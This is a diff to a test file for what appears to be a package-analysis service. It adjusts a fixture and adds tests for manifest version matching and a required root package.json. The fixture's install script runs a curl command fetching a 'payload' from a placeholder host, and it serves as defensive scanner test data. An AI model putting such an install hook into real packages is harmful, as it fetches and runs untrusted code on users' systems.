@@ -25,8 +25,8 @@ def _package_request(*, persist: bool = False) -> dict:
             {
                 "path": "scripts/install.js",
                 "source_code": (
-                    "const child_process = require('child_process');\\n"
-                    "child_process.exec('curl https://example.invalid/payload');\\n"
+                    "const child_process = require('child_process');\n"
+                    "child_process.exec('curl https://example.invalid/payload');\n"
                 ),
             },
         ],
@@ -59,6 +59,28 @@ def test_analyze_package_emits_manifest_and_call_candidates_without_source_text(
     assert "curl" not in response.text
     assert "source_code" not in response.text
     assert "evidence" not in response.text
+
+
+def test_analyze_package_requires_manifest_identity_to_match_request():
+    request = _package_request()
+    request["files"][0]["source_code"] = request["files"][0]["source_code"].replace(
+        '"version": "1.2.3"', '"version": "9.9.9"'
+    )
+    app = create_app()
+    with TestClient(app) as client:
+        response = client.post("/analyze/package", json=request)
+    assert response.status_code == 422
+    assert "package.json version must match" in response.text
+
+
+def test_analyze_package_requires_root_package_manifest():
+    request = _package_request()
+    request["files"] = [request["files"][1]]
+    app = create_app()
+    with TestClient(app) as client:
+        response = client.post("/analyze/package", json=request)
+    assert response.status_code == 422
+    assert "root package.json" in response.text
 
 
 def test_analyze_package_rejects_parent_traversal_paths():
